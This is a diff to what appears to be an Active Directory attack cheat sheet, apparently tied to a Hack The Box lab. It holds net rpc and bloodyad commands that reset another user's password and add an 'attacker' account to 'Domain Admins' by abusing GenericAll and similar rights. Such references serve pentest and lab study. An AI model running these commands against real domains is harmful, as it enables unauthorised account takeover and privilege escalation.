@@ -23,7 +23,7 @@ net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser
 bloodyad --host ip -d domain -u username -p pwd set password victim 'NewPassw0rd!'
 ```
 
-**GenericAll** - Change Password.
+**GenericAll** - Over User/Group Change Password/add to group.
 
 **AddKeyCredentialLink** - Shadow Credentials Attack.
 
@@ -59,6 +59,7 @@ net group "Management Department" stephanie /add /domain
 Add the user to the target group
 ```
 net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
+bloodyad --host ip -d domain -u attacker -p pwd add groupMember "Domain Admins" attacker
 ```
 
 ### Abusing WriteOwner over User
